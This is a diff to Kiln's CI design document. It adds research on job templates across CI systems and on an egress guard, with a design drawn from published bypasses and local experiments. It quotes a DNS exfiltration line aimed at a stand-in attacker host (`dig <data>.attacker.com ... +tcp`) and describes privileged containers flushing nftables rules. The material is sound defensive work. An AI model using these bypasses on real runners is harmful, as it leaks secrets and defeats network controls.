@@ -65,6 +65,132 @@ Before planning C2, more research online on the libraries, registries and the co
 | **First-party layout:** GitHub's `actions/*` and GitLab's `components/*` are a project each; Tekton's catalog and Dagger's modules are monorepos. Public Fulcio trusts GitHub and GitLab issuers, not Kiln's own OIDC (S6) | `components/` in the Kiln repo, tagged `setup-go/v1.2.0`, published from Kiln's own pipeline and signed with a P-256 project key whose public half is built into Kiln (decided with the user). Rotation takes a Kiln release |
 | **zot implements the referrers API; CNCF Distribution 2.x doesn't** ([cosign#3253](https://github.com/sigstore/cosign/issues/3253), [Chainguard](https://www.chainguard.dev/unchained/building-towards-oci-v1-1-support-in-cosign)) | Tests run a zot container for referrers and a Distribution one for the fallback tag |
 
+## C3 deep-dive: templates (2026-11-28)
+
+Before planning C3, more research online on job-level reuse in other CI systems, read from their reference pages. The egress guard is researched separately. Each finding, and what it suggests for Kiln:
+
+| Finding | What it suggests |
+|---|---|
+| **GitHub reusable workflows:** a job with `uses:` may have only `name`, `uses`, `with`, `secrets`, `strategy`, `needs`, `if`, `concurrency`, `permissions` and `cache-mode`. It has no `runs-on`, `env`, `steps`, `timeout-minutes` or `environment`. Up to 10 levels and 50 workflows per file. Inputs are `boolean`, `number` or `string`; the docs only state that required secrets are enforced. The caller's `env` doesn't reach the called workflow, and outputs are declared twice (`jobs.<id>.outputs`, then `on.workflow_call.outputs`). The called jobs show as `caller / called` in checks (seen in use; not on the reference page) ([reference](https://docs.github.com/en/actions/reference/workflows-and-actions/reusing-workflow-configurations), [how-to](https://docs.github.com/en/actions/how-tos/reuse-automations/reuse-workflows)) | A short allowlist of keys next to `uses:`, so a caller can't reshape the template's jobs |
+| **GitHub `secrets: inherit`** passes every secret, including ones the called workflow never declares. Explicit secrets pass one hop only. A called workflow sees the caller's name in `github.workflow`, so a shared `concurrency.group` can cancel the caller | No inherit. The template names the secrets it wants, and the caller maps them |
+| **GitLab components** are text: `$[[ inputs.x ]]` is substituted before the YAML is parsed. A whole-value use keeps the input's type; inside a string it's text. The docs give no structural guarantee: they say to use `options`, `regex` or typed inputs, and that `posix_escape` "is not for security purposes". Types: `string`, `number`, `boolean`, `array`; `spec:inputs:rules` (18.7) picks options and defaults conditionally. At most 20 inputs and 150 includes ([inputs](https://docs.gitlab.com/ci/inputs/), [components](https://docs.gitlab.com/ci/components/), [includes](https://docs.gitlab.com/ci/yaml/includes/)) | Confirms the decision to substitute into IR nodes, never into text |
+| **GitLab job names and overrides:** a component names its jobs from an input (`"$[[ inputs.job-prefix ]]-scan"`). A job in the including file with the same name is deep-merged onto the included one. Maps merge; arrays such as `script` and `rules` are replaced. Two jobs with the same name silently become one | Kiln shouldn't merge. Name clashes are a compile error, and the caller's key names the jobs |
+| **Azure Pipelines templates** are typed: `string`, `number`, `boolean`, `object`, `step`, `stepList`, `job`, `jobList`, `stage`, `stageList`… An `extends` template walks the user's `stepList`, refuses or rewrites script steps, and adds steps before and after (CredScan). The *required template* check on a resource fails a run that doesn't extend the named template. Limits: 100 files, 100 levels of nesting, 20 MB while parsing ([templates](https://learn.microsoft.com/en-us/azure/devops/pipelines/process/templates), [parameters](https://learn.microsoft.com/en-us/azure/devops/pipelines/process/template-parameters), [security](https://learn.microsoft.com/en-us/azure/devops/pipelines/security/templates)) | A `steps` input type is what makes "the platform's template wraps your steps" possible: a template sets up, runs the caller's steps, then scans and publishes. It's also what required templates (milestone 4) build on |
+| **CircleCI orb jobs:** parameters are `string`, `boolean`, `integer`, `enum`, `executor`, `steps`, `env_var_name`. Every job invocation accepts `pre-steps` and `post-steps`; no other key of the job can be overridden. `<< parameters.x >>` is spliced as text, also into `run:`. `env_var_name` passes a secret by its *name*, never its value. `circleci config process` prints the expanded config. Versions: exact (recommended), `1.2`, `1`, `volatile` (not recommended) ([reusing config](https://circleci.com/docs/reference/reusing-config/), [best practices](https://circleci.com/docs/orbs/author/orbs-best-practices)) | A `steps` input covers what pre/post-steps do, with the template choosing where they go. Secrets are passed by name, as with `env_var_name` |
+| **Buildkite pipeline templates** are static: "they define a fixed set of pipeline steps and don't support variables, parameters, or runtime substitution". Only admins write them, and an org can require one on every pipeline. Enterprise plan only ([docs](https://buildkite.com/docs/pipelines/governance/templates)) | Governance first, reuse second. Kiln's origin on every job gives both |
+| **No CVE was found for template inputs** in GitLab or GitHub. The documented risk is text-splicing an input into a script, the same pattern as `${{ github.event.* }}` in `run:` ([Wiz, 2026](https://www.wiz.io/blog/github-actions-security-pwn-request-reckoning)). Kiln already refuses `${{ }}` in `run:` | Inputs reach scripts only through env, as everywhere else in Kiln |
+
+### What Kiln has to build on
+
+- `uses:` and `with:` at job level are reserved in the compiler (`JOB_FUTURE`) and refused.
+- Step components already have typed inputs (`string`, `bool`, `int`, `list(string)`), defaults, required checks and CEL in `with:`, all checked when the pipeline compiles. `Files` reads local component trees. The lock and the resolver fetch published ones.
+- **Cache presets carry an origin** (`kiln/presets/cache/<name>@builtin`), and `kiln plan --expand` prints it.
+- **A job key with a matrix already stands for all its instances** in `needs:`. A template key that expands to several jobs can work the same way.
+- **The server compiles before runners fetch.** Step components are fetched when a job runs. A template's YAML is needed when the pipeline compiles. The server therefore has to resolve a template from its digest cache before it compiles, and `kiln plan` without a server has to fetch from the registry.
+
+### Open choices for templates
+
+**Decided 2026-11-28:** the user took the recommendation on all seven.
+
+1. **How many jobs a template makes.**
+   - *Others:* GitHub and GitLab: any number. CircleCI: an orb job is one job. Azure: a job template is one or more.
+   - *Recommendation:* any number, under `jobs:` in the manifest. A one-job template takes the caller's key as its name. In a template with several jobs, each is `<key>/<job>`, and `needs: [<key>]` means all of them, as with a matrix key. The `/` follows GitHub's `caller / called`.
+2. **Which keys a caller may set next to `uses:`.**
+   - *Others:* GitHub allows `needs`, `if`, `strategy`, `concurrency`, `permissions` and `secrets`. CircleCI allows `name`, `requires`, `matrix`, `pre-steps` and `post-steps`. GitLab deep-merges anything.
+   - *Recommendation:* `needs`, `if`, `matrix`, `with` and `secrets` (the mapping, choice 4). Anything else is the template's business, and the template can expose it as an input. No merging.
+3. **A `steps` input type.**
+   - *Others:* Azure has `stepList`. CircleCI has `steps`, plus `pre-steps`/`post-steps`. GitHub and GitLab have none.
+   - *Recommendation:* yes, in C3: one more input type, `steps`. The template places the steps with `- steps: ${{ inputs.build }}`, which is a structural placeholder, not text. The caller's steps can't use other templates, because there's no nesting. This is what a platform team's "go-service" needs, and what required templates check in milestone 4.
+4. **Secrets.**
+   - *Others:* GitHub passes secrets explicitly or with `inherit`. CircleCI passes a secret's name (`env_var_name`). GitLab uses CI variables, with no declaration.
+   - *Recommendation:* the template's steps grant secrets by the template's own names. The caller maps them to its secrets (`secrets: {npm: NPM_PUBLISH}`), and an unmapped name is a compile error. No `inherit`. The org's release rules apply to the caller's names, as today.
+5. **Nesting.**
+   - *Others:* GitHub allows 10 levels, Azure 100, and GitLab allows it but discourages it.
+   - *Recommendation:* templates use step components but not other templates, for now. That matches "no nesting" for step components, keeps the lock and the origins flat, and can be lifted later.
+6. **Structural conditionals.**
+   - *Others:* Azure's `${{ if }}` and `${{ each }}` change the shape at compile time. GitLab has `spec:inputs:rules`. GitHub has none.
+   - *Recommendation:* none. A template varies through `if:` on jobs and steps (CEL, constant inputs fold when the pipeline compiles) and through `steps` inputs. `kiln plan --expand` then shows the same jobs for every caller.
+7. **Where a template's manifest lives.**
+   - *Others:* GitLab uses `templates/<name>.yml` or `templates/<name>/template.yml`. GitHub uses `.github/workflows/<file>`.
+   - *Recommendation:* the same `component.yaml`, with `jobs:` in place of `runs:`. A manifest with both is an error. It's locked, published and signed exactly as a step component, so C2's code covers it.
+
+## C3 deep-dive: the egress guard (2026-11-28)
+
+Before planning C3, more research on egress filtering: published bypasses of harden-runner and BullFrog, how sandbox products filter by domain, Docker's nftables backend. It also includes two experiments on this machine (Docker 29.9.2 with the iptables backend, kernel 7.0). The harden-runner section under Prior art describes how it installs itself. This section is about what gets past it.
+
+### Experiments (2026-11-28)
+
+- **nftables works inside a container that has `CAP_ADD NET_ADMIN`,** in that container's own network namespace. A table, a drop-policy chain and a set with timeouts load without any host setup.
+- **The design in section 10 doesn't hold with `docker: true`.** With `docker: true`, the job runs in the network namespace of a *privileged* dind sidecar. A peer container started there with `--network container:<job> --privileged` ran `nft flush ruleset` and removed the guard's rules. Any step can start such a container through the job's own Docker daemon (`docker run --privileged --network host`, where "host" is dind's namespace, which is the job's). A guard with `NET_ADMIN` *in the job's namespace* therefore stops nothing once `docker: true` is on.
+- **A guard as the job's gateway holds.**
+  - Setup:
+    - the job sits on its own `--internal` Docker network;
+    - the guard is on that network and on an outgoing one;
+    - a one-off helper sets the job's default route to the guard;
+    - the guard forwards and masquerades, and filters in its own `forward` chain.
+  - Results:
+    - an allowed IP connected;
+    - an unlisted one was dropped (the guard's counter went up);
+    - a privileged peer in the job's namespace flushed the job's rules, then pointed the default route at the bridge address: both times it was still blocked.
+
+  The rules live in the guard's namespace, which nothing in the job can reach.
+- **Not checked:** whether the job can reach services on the *host* through the internal network's bridge address. The test needed a listener on the host, which wasn't allowed here. Docker's `com.docker.network.bridge.inhibit_ipv4` option creates the bridge with no host address. Check it while building.
+
+### Findings
+
+| Finding | What it suggests |
+|---|---|
+| **harden-runner, DNS over TCP** (CVE-2026-32946) and **DoH through an allowed resolver** (CVE-2026-32947). `dig <data>.attacker.com @8.8.8.8 +tcp` leaked data, and so did a base64url DNS query sent to `dns.google/dns-query`. Its dashboard showed 0 destinations, or only github.com. Fixed in 2.16.0 (community tier), reported Dec 2025, published Mar 2026 ([blog](https://devansh.bearblog.dev/harden-runner-bypass/), [GHSA-46g3](https://github.com/advisories/GHSA-46g3-37rh-v698), [GHSA-g699](https://github.com/step-security/harden-runner/security/advisories/GHSA-g699-3x6g-wm3g)) | The guard must be the only resolver the job can reach (a gateway gives that), and in block mode it answers only for allowed names. A query for any other name never leaves the guard, so subdomain exfiltration through a public resolver has nowhere to go. Known DoH endpoints in `allow:` get a warning |
+| **BullFrog, shared IP:** once an allowed name resolves, its IP goes into an nftables allow set and "any traffic to that IP is permitted". Another virtual host on the same IP (a CDN, Cloudflare, CloudFront) is then reachable with a different `Host` header. The author calls it "a fundamental design flaw" of IP allowlists, unfixed ([blog](https://devansh.bearblog.dev/virtual-hosting-bypass/)) | IP sets alone aren't enough on shared infrastructure. On port 443, the guard checks the TLS SNI against the allowlist; on port 80, the `Host` header |
+| **BullFrog, DNS over TCP pipelining:** only the first DNS message in a TCP segment was checked, so a second query carried the data. Unfixed at disclosure ([blog](https://devansh.bearblog.dev/bullfrog-dns-pipelining/)). The BullFrog README says root "can be used to bypass egress filtering entirely", and that container jobs aren't supported | Parse every message, or better, answer DNS from the guard and never forward the job's packets. Kiln's steps never have root on the machine |
+| **Sandbox products filter by SNI and Host.** E2B: Host on 80, SNI on 443, other ports by CIDR only, QUIC not filterable, and allowing a domain allows all traffic to 8.8.8.8 ([E2B](https://docs.e2b.dev/network/internet-access)). Vercel: SNI, with TLS terminated only for rules that rewrite; it says outright that "a client inside the sandbox can send an allowlisted hostname as the SNI while sending a different hostname in the HTTP Host header", and that literal IPs or a custom resolver get around SNI filtering on allowed ranges ([Vercel](https://vercel.com/docs/sandbox/concepts/firewall)). Wildcards: `*.example.com` matches subdomains but not the apex (Vercel); Depot's version includes the apex ([Depot](https://depot.dev/docs/network-policies)) | SNI plus IP sets is what the industry ships. **Domain fronting** (the right SNI, another tenant's `Host`) and **ECH** (the SNI is hidden) are limits no filter fixes without intercepting TLS. Write them down as limits rather than pretend otherwise. Block UDP 443, so QUIC falls back to TCP and the SNI can be read |
+| **Cilium's `toFQDNs`** proxies DNS and allows the IPs from answers. Programs reuse IPs after the TTL, so Cilium keeps them for at least `--tofqdns-min-ttl` (default 3600 s). dnsmasq's `nftset=` does the same into an nftables set; its maintainer advises a set timeout above dnsmasq's `max-cache-ttl` ([Cilium](https://pkg.go.dev/github.com/cilium/cilium/pkg/fqdn), [OpenWrt](https://openwrt.org/docs/guide-user/firewall/filtering_traffic_at_ip_addresses_by_dns)) | IPs learnt from DNS stay in the set for the whole job: jobs are short, and dropping a live connection mid-download is worse than keeping an address |
+| **Docker 29's nftables backend is experimental,** has no `DOCKER-USER` chain, and Docker says users should keep to tables of their own. An `accept` in one table doesn't override a `drop` in another ([Docker](https://docs.docker.com/engine/network/firewall-nftables/)). This machine runs the iptables backend | The guard keeps its rules in its own namespace and its own table, never Docker's, so the runner host's backend doesn't matter. The guard image needs only the kernel's `nf_tables`, which is loaded here |
+| **GitHub is previewing a native egress firewall** for hosted Linux runners (Oct 2026; StepSecurity's post, and roadmap [#821](https://github.com/github/roadmap/issues/821)). Its mechanism isn't documented yet. Depot, Namespace and Vercel sell domain allowlists | Egress allowlists are becoming expected. Kiln's version is declared in the pipeline, per job, with a per-step report |
+
+### What changes in the design (section 10)
+
+- **A guard is the job's gateway, not a peer in its namespace.**
+  - The job gets an internal network of its own, with the guard as its default route and its DNS.
+  - The guard has `NET_ADMIN` in *its own* namespace only.
+  - `docker: true` is covered without asking dind for anything: dind's containers sit behind the job's namespace, so their traffic also leaves through the guard. Dind's pulls of images do too, so registries must be allowed.
+- **It fails closed by construction.**
+  - If the guard dies, the job has no route out.
+  - The job's first step waits until the guard reports ready, as services do with `ready:`.
+- **Services keep sharing the job's namespace.** Their traffic to each other stays on loopback; their traffic outward goes through the guard like the job's.
+- **The runner pulls the job's `image:` with its own daemon,** outside the guard.
+
+### Open choices for the egress guard
+
+**Decided 2026-11-28:** the user took the recommendation on all eight.
+
+1. **Topology.**
+   - *Others:* harden-runner and BullFrog filter on the VM, as root. E2B and Vercel filter outside the sandbox.
+   - *Recommendation:* the gateway, as tested: the job is behind the guard on an internal network. It holds with `docker: true`, and a privileged step can't touch it.
+2. **What block mode checks.**
+   - *Others:* BullFrog uses only IP sets from DNS answers (shared-IP bypass). E2B and Vercel use SNI and Host plus CIDR. Intercepting TLS is the only fix for fronting (MITRE T1090.004).
+   - *Recommendation:* IP sets from the guard's own DNS answers, plus the SNI on TCP 443 and `Host` on 80, checked against the name the address was resolved for. UDP 443 is refused, so QUIC falls back. Other ports are by IP set only. No TLS interception. Fronting and ECH are written down as limits.
+3. **DNS.**
+   - *Others:* harden-runner forwarded queries to upstream resolvers. Cilium and dnsmasq answer, then fill the set.
+   - *Recommendation:* the guard is the job's only resolver and resolves upstream itself. In block mode a name that isn't allowed gets `REFUSED`, so it never leaves the guard. In audit mode every name resolves and is recorded. Answers stay in the set for the job's lifetime.
+4. **How the guard is built.**
+   - *Options:*
+     - dnsmasq with `nftset=` (needs a libnftables build), `nft`, and a small SNI proxy;
+     - one Rust binary (`hickory-proto` for DNS, netlink for nftables: Mullvad's `nftnl` crate is MIT/Apache; check licences);
+     - CoreDNS plus a plugin.
+   - *Recommendation:* one Rust binary in the Kiln repo, in a distroless image, published as `kiln/egress-guard`. The SNI and Host check and the per-step report are custom either way, and one process avoids keeping three in step.
+5. **Which hosts are allowed.**
+   - *Others:* harden-runner allows GitHub's own hosts by default. E2B always allows its resolver. Depot always allows its own hosts.
+   - *Recommendation:* the union of the job's `allow:` and the `network:` lists of its components; nothing implicit, since the runner talks to Kiln from outside the job. Add data presets for common groups, in the style of the cache presets (`docker-hub`, `github`, `npm`, `pypi`, `crates`, `go`), so `allow: [preset: npm]` says what it means. Wildcards: `*.example.com` matches subdomains only, as at Vercel; the apex is listed separately.
+6. **The per-step report.**
+   - *Others:* harden-runner attributes connections to steps. E2B and Vercel don't.
+   - *Recommendation:* the guard writes JSON lines (time, name, address, port, SNI, verdict) to a volume. After the job, the runner matches them to the steps' start and end times. Steps in a job run one at a time, so time is enough, and services' traffic shows as "during step N". It's shown by `kiln run`, `kiln view` and the API, and in audit mode it ends with a ready-to-paste `allow:` list.
+7. **What a blocked connection sees.**
+   - *Others:* E2B accepts first, so blocked connections can look successful.
+   - *Recommendation:* reject (TCP reset, ICMP unreachable), so the tool fails fast, and the report names the host. Block mode's failure message points to the report.
+8. **What a guard may ask for.**
+   - *Recommendation:* a single `needs: { gateway: true }` in the manifest replaces `capabilities: [NET_ADMIN]` and `dns: true`. Only first-party guards may ask for it, unless policy names others. A job has at most one gateway guard. Other guards, which watch without routing, come later.
+
 ## Kiln today
 
 - `uses:` and `with:` are reserved keys in the compiler (`crates/kiln-pipeline/src/compile.rs`, `JOB_FUTURE` and `STEP_FUTURE`) and are refused. Nothing resolves or runs a component.
